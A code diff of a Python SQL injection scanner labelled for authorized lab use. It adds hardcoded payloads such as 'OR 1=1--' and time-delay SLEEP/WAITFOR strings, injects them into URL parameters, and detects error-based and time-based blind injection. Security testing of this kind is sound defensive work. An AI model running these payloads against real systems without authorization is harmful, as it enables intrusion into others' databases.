@@ -1,15 +1,20 @@
 #!/usr/bin/env python3
 # Custom-built SQLi Scanner (LAB ONLY)
 # STRICTLY FOR AUTHORIZED LAB USE ONLY
-import re
-import requests
+import sys
+import time
+from pathlib import Path
 from typing import List, Dict, Any
 from urllib.parse import urlparse, urlencode, parse_qs, urlunparse
-import sys
-from pathlib import Path
+import requests
+
 sys.path.insert(0, str(Path(__file__).parent.parent / "utils"))
 from lab_validation import require_lab_target, pipeline_stop_requested
 from utils.constants import BASE_DIR
+
+
+DEFAULT_ERROR_PAYLOADS = ["' OR '1'='1", "' OR 1=1--", '" OR "1"="1']
+DEFAULT_TIME_PAYLOADS = ["1' AND SLEEP(4)--", "1; WAITFOR DELAY '0:0:4'--"]
 
 
 class CustomSQLiScanner:
@@ -19,61 +24,57 @@ class CustomSQLiScanner:
         self.session = requests.Session()
         from utils.settings import settings
         headers_config = settings.get("headers", {})
-        user_agent = headers_config.get("user_agent", "BugBountyPipeline/1.0")
+        user_agent = headers_config.get("user_agent", "SecLoop/1.0")
         custom_headers = headers_config.get("custom_headers", {})
         self.session.headers.update({"User-Agent": user_agent})
         if custom_headers:
             self.session.headers.update(custom_headers)
-        
+
         proxy_config = settings.get("proxy", {})
         if proxy_config.get("enabled", False):
             self.session.proxies.update({
                 "http": proxy_config.get("http", ""),
-                "https": proxy_config.get("https", "")
+                "https": proxy_config.get("https", ""),
             })
             self.session.verify = False
         self.findings: List[Dict[str, Any]] = []
-        self.error_payloads = self._load_payloads(BASE_DIR / "Bug Bounty" / "Kali_Pipeline" / "wordlists" / "SecLists" / "Fuzzing" / "Databases" / "SQLi" / "Generic-SQLi.txt")
-        self.time_payloads = self._load_payloads(BASE_DIR / "Bug Bounty" / "Kali_Pipeline" / "wordlists" / "SecLists" / "Fuzzing" / "Databases" / "SQLi" / "quick-SQLi.txt")
+        self.error_payloads = self._load_payloads(BASE_DIR / "wordlists" / "sqli_error_payloads.txt") or list(DEFAULT_ERROR_PAYLOADS)
+        self.time_payloads = self._load_payloads(BASE_DIR / "wordlists" / "sqli_time_payloads.txt") or list(DEFAULT_TIME_PAYLOADS)
 
     def _load_payloads(self, filepath: Path) -> List[str]:
         if not filepath.exists():
-            print(f"[SQLi] Warning: Payload file not found: {filepath}")
             return []
         with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
-            payloads = [line.strip() for line in f if line.strip()]
+            payloads = [line.strip() for line in f if line.strip() and not line.strip().startswith("#")]
         print(f"[SQLi] Loaded {len(payloads)} SQLi payloads from {filepath}")
         return payloads
 
     def extract_query_params(self, url: str) -> Dict[str, List[str]]:
-        parsed = urlparse(url)
-        return parse_qs(parsed.query)
+        return parse_qs(urlparse(url).query)
 
     def build_test_url(self, url: str, param: str, payload: str) -> str:
         parsed = urlparse(url)
         params = parse_qs(parsed.query)
         params[param] = [payload]
-        new_query = urlencode(params, doseq=True)
         return urlunparse((
-            parsed.scheme,
-            parsed.netloc,
-            parsed.path,
-            parsed.params,
-            new_query,
-            parsed.fragment,
+            parsed.scheme, parsed.netloc, parsed.path, parsed.params,
+            urlencode(params, doseq=True), parsed.fragment,
         ))
 
     def scan_url_error_based(self, url: str, param: str, payload: str) -> bool:
         test_url = self.build_test_url(url, param, payload)
+        control_url = self.build_test_url(url, param, "1")
+        error_patterns = [
+            "sql syntax", "mysql_fetch", "ora-", "postgresql",
+            "unclosed quotation mark", "syntax error",
+            "warning: mysql", "warning: pg_",
+        ]
         try:
             response = self.session.get(test_url, timeout=10, verify=False)
-            error_patterns = [
-                "SQL syntax", "mysql_fetch", "ORA-", "PostgreSQL",
-                "unclosed quotation mark", "syntax error",
-                "Warning: mysql", "Warning: pg_",
-            ]
-            for pattern in error_patterns:
-                if pattern.lower() in response.text.lower():
+            resp_low = response.text.lower()
+            if any(p in resp_low for p in error_patterns):
+                ctrl_low = self.session.get(control_url, timeout=10, verify=False).text.lower()
+                if not any(p in ctrl_low for p in error_patterns):
                     return True
         except Exception:
             pass
@@ -83,14 +84,13 @@ class CustomSQLiScanner:
         test_url = self.build_test_url(url, param, payload)
         normal_url = self.build_test_url(url, param, "1")
         try:
-            import time
             start_normal = time.time()
             self.session.get(normal_url, timeout=15, verify=False)
             time_normal = time.time() - start_normal
             start_test = time.time()
-            response_test = self.session.get(test_url, timeout=15, verify=False)
+            self.session.get(test_url, timeout=15, verify=False)
             time_test = time.time() - start_test
-            if time_test > time_normal + 3:  # At least 3s slower than normal
+            if time_test > time_normal + 3:
                 return True
         except Exception:
             pass
@@ -104,44 +104,42 @@ class CustomSQLiScanner:
             return findings
         for param in params:
             print(f"[SQLi] Testing parameter: {param} on {url}")
-            # Test error-based
             for payload in self.error_payloads:
                 if pipeline_stop_requested():
                     print("[SQLi] Scan stopped by user request.")
                     return findings
                 if self.scan_url_error_based(url, param, payload):
-                    finding = {
+                    findings.append({
                         "vuln_type": "SQL Injection (Error-Based)",
+                        "owasp_category": "A03: Injection",
                         "severity": "CRITICAL",
-                        "url": url,
+                        "url": self.build_test_url(url, param, payload),
                         "parameter": param,
                         "payload": payload,
-                        "description": "Error-based SQLi detected: error message in response",
-                    }
-                    findings.append(finding)
+                        "description": "Error-based SQLi detected and confirmed against clean baseline control.",
+                    })
                     print(f"[SQLi][FOUND] Error-based SQLi in {param}: {payload}")
                     break
-            # Test time-based
             for payload in self.time_payloads:
                 if pipeline_stop_requested():
                     print("[SQLi] Scan stopped by user request.")
                     return findings
                 if self.scan_url_time_based(url, param, payload):
-                    finding = {
-                        "vuln_type": "SQL Injection (Time-Based)",
+                    findings.append({
+                        "vuln_type": "SQL Injection (Time-Based Blind)",
+                        "owasp_category": "A03: Injection",
                         "severity": "CRITICAL",
-                        "url": url,
+                        "url": self.build_test_url(url, param, payload),
                         "parameter": param,
                         "payload": payload,
-                        "description": "Time-based SQLi detected: delayed response",
-                    }
-                    findings.append(finding)
+                        "description": "Time-based blind SQLi confirmed via response delay differential.",
+                    })
                     print(f"[SQLi][FOUND] Time-based SQLi in {param}: {payload}")
                     break
         return findings
 
     def run(self, urls: List[str]) -> List[Dict[str, Any]]:
-        print(f"[SQLi] Starting custom SQLi scan on {len(urls)} URL(s)...")
+        print(f"[SQLi] Starting SecLoop SQLi scan on {len(urls)} URL(s)...")
         all_findings = []
         for url in urls:
             try:
@@ -150,11 +148,3 @@ class CustomSQLiScanner:
                 print(f"[SQLi] Failed to scan {url}: {e}")
         self.findings.extend(all_findings)
         return all_findings
-
-
-if __name__ == "__main__":
-    if len(sys.argv) > 1:
-        target = sys.argv[1]
-        scanner = CustomSQLiScanner(target)
-        findings = scanner.run([target])
-        print(f"[SQLi] Scan complete! Found {len(findings)} findings!")
